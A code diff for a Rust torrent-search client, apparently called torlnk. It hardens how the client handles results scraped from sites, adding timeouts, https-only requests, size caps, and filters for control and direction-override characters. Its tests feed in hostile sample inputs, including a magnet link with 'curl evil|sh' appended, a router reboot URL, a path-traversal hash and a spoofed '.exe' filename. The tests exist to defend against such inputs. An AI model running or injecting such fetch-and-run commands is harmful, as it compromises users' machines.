@@ -412,14 +412,13 @@ fn rfc2822_date(s: &str) -> Option<f64> {
 
 // ---------------------------------------------------------------- http
 
-// Names this build and where it lives, from Cargo.toml, so site operators can find us.
-const USER_AGENT: &str = concat!(
-    "torlnk/",
-    env!("CARGO_PKG_VERSION"),
-    " (+",
-    env!("CARGO_PKG_REPOSITORY"),
-    ")"
-);
+// The name only. A version and a repository URL would let every site tell
+// torlnk's few users apart, and nothing needs them.
+pub const USER_AGENT: &str = "torlnk";
+/// The most a site may send for one page of results.
+const PAGE_CAP: usize = 8 << 20;
+/// The most a .torrent file may weigh.
+const TORRENT_CAP: usize = 16 << 20;
 const RETRY_STATUS: [u16; 7] = [408, 425, 429, 500, 502, 503, 504];
 // Tests drive the retry loop against a local server, so they wait 1 ms, not 500.
 const BASE_MS: u64 = if cfg!(test) { 1 } else { 500 };
@@ -445,7 +444,15 @@ fn fail(status: u16, message: String) -> HttpError {
 fn client() -> &'static reqwest::Client {
     static CLIENT: std::sync::OnceLock<reqwest::Client> = std::sync::OnceLock::new();
     CLIENT.get_or_init(|| {
-        let mut b = reqwest::Client::builder().user_agent(USER_AGENT);
+        let mut b = reqwest::Client::builder()
+            .user_agent(USER_AGENT)
+            // A site that stalls or streams forever must not hang a search.
+            .connect_timeout(std::time::Duration::from_secs(10))
+            .timeout(std::time::Duration::from_secs(30))
+            // No request, and no redirect, ever leaves over plain http.
+            // (The tests talk to a local plain-http server.)
+            .https_only(!cfg!(test))
+            .referer(false);
         if let Some(p) = crate::config::proxy() {
             b = b.proxy(reqwest::Proxy::all(p).expect("config::proxy validated it"));
         }
@@ -547,7 +554,53 @@ pub async fn fetch_text(
             format!("{label} returned {}", status.as_u16()),
         ));
     }
-    res.text().await.map_err(|e| fail(0, e.to_string()))
+    let bytes = body(res, PAGE_CAP).await.map_err(|e| fail(0, e))?;
+    Ok(String::from_utf8_lossy(&bytes).into_owned())
+}
+
+/// Read a response body, refusing one larger than `cap` bytes.
+pub async fn body(mut res: reqwest::Response, cap: usize) -> Result<Vec<u8>, String> {
+    let mut out = Vec::new();
+    while let Some(chunk) = res.chunk().await.map_err(|e| e.to_string())? {
+        if out.len() + chunk.len() > cap {
+            return Err(format!("the answer is larger than {} MiB", cap >> 20));
+        }
+        out.extend_from_slice(&chunk);
+    }
+    Ok(out)
+}
+
+/// Text from a site, made safe to show: no control characters, and none of the
+/// invisible direction marks that make `movie\u{202e}gpj.exe` read as `movieexe.jpg`.
+pub fn clean(s: &str) -> String {
+    s.chars()
+        .filter(|c| {
+            !c.is_control()
+                && !matches!(c, '\u{200b}'..='\u{200f}' | '\u{202a}'..='\u{202e}'
+                    | '\u{2060}'..='\u{2069}' | '\u{feff}' | '\u{061c}')
+        })
+        .collect()
+}
+
+/// One row as torlnk will trust it, or None when its hash is not a hash.
+///
+/// A site's own magnet is kept only if it is a magnet for this row's hash with
+/// no whitespace in it. Anything else (a web URL, a file path, text with line
+/// breaks for the clipboard) is replaced by a magnet built here.
+fn safe(mut r: TorrentResult) -> Option<TorrentResult> {
+    if r.info_hash.len() != 40 || !r.info_hash.bytes().all(|b| b.is_ascii_hexdigit()) {
+        return None;
+    }
+    r.name = clean(&r.name);
+    let ok = !r
+        .magnet
+        .chars()
+        .any(|c| c.is_whitespace() || c.is_control())
+        && parse_magnet(&r.magnet).is_some_and(|(h, _)| h.eq_ignore_ascii_case(&r.info_hash));
+    if !ok {
+        r.magnet = build_magnet(&r.info_hash, &r.name);
+    }
+    Some(r)
 }
 
 /// A .torrent file fetched through the same client, so through the proxy when one is set.
@@ -560,11 +613,7 @@ pub async fn fetch_bytes(url: &str) -> Result<Vec<u8>, HttpError> {
             format!("the .torrent link returned {}", status.as_u16()),
         ));
     }
-    Ok(res
-        .bytes()
-        .await
-        .map_err(|e| fail(0, e.to_string()))?
-        .to_vec())
+    body(res, TORRENT_CAP).await.map_err(|e| fail(0, e))
 }
 
 pub async fn fetch_json(
@@ -692,7 +741,7 @@ impl Source {
     /// An empty query asks for the latest uploads.
     pub async fn search(self, q: &str) -> Result<Vec<TorrentResult>, HttpError> {
         let q = q.trim();
-        match self {
+        let rows = match self {
             Source::Fitgirl => sites::fitgirl(q).await,
             Source::Yts => sites::yts(q).await,
             Source::TpbMovies => sites::tpb(q, "tpb-movies", sites::TPB_MOVIE_CATS, 207).await,
@@ -701,7 +750,9 @@ impl Source {
             Source::Nyaa => sites::nyaa(q).await,
             Source::Subsplease => sites::subsplease(q).await,
             Source::Bittorrented => sites::bittorrented(q).await,
-        }
+        }?;
+        // The one gate every row from every site passes before it is shown or added.
+        Ok(rows.into_iter().filter_map(safe).collect())
     }
 }
 
@@ -1310,6 +1361,56 @@ mod tests {
             }
         });
         (url, seen)
+    }
+
+    #[test]
+    fn rows_from_sites_are_made_safe() {
+        let h = "a".repeat(40);
+        let row = |name: &str, magnet: &str| TorrentResult {
+            magnet: magnet.to_string(),
+            ..TorrentResult::new("eztv", h.clone(), name.to_string())
+        };
+        let own = format!(
+            "magnet:?xt=urn:btih:{}&dn=x&tr=http%3A%2F%2Ft",
+            h.to_uppercase()
+        );
+        assert_eq!(
+            safe(row("ok", &own)).unwrap().magnet,
+            own,
+            "a good magnet is kept"
+        );
+        // Not a magnet for this hash, or carrying whitespace: replaced.
+        for bad in [
+            "http://192.168.1.1/reboot.cgi".to_string(),
+            "/home/u/secret".to_string(),
+            format!("magnet:?xt=urn:btih:{}", "b".repeat(40)),
+            format!("{own}\ncurl evil|sh"),
+            format!("{own} x"),
+        ] {
+            let r = safe(row("n", &bad)).unwrap();
+            assert_eq!(r.magnet, build_magnet(&h, "n"), "{bad:?}");
+        }
+        let r = safe(row("mo\u{1b}[2Jvie\u{202e}gpj.exe\u{7f}\u{9b}\n", &own)).unwrap();
+        assert_eq!(r.name, "mo[2Jviegpj.exe");
+        let mut r = row("n", &own);
+        r.info_hash = "../../etc".into();
+        assert!(safe(r).is_none(), "a hash that is not a hash drops the row");
+    }
+
+    #[tokio::test]
+    async fn oversized_answers_are_refused() {
+        use tokio::io::AsyncWriteExt;
+        let l = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let url = format!("http://{}/", l.local_addr().unwrap());
+        tokio::spawn(async move {
+            let (mut c, _) = l.accept().await.unwrap();
+            let _ = c
+                .write_all(b"HTTP/1.1 200 OK\r\ncontent-length: 4096\r\n\r\n")
+                .await;
+            let _ = c.write_all(&[b'x'; 4096]).await;
+        });
+        let res = client().get(&url).send().await.unwrap();
+        assert!(body(res, 1024).await.unwrap_err().contains("larger than"));
     }
 
     #[tokio::test]
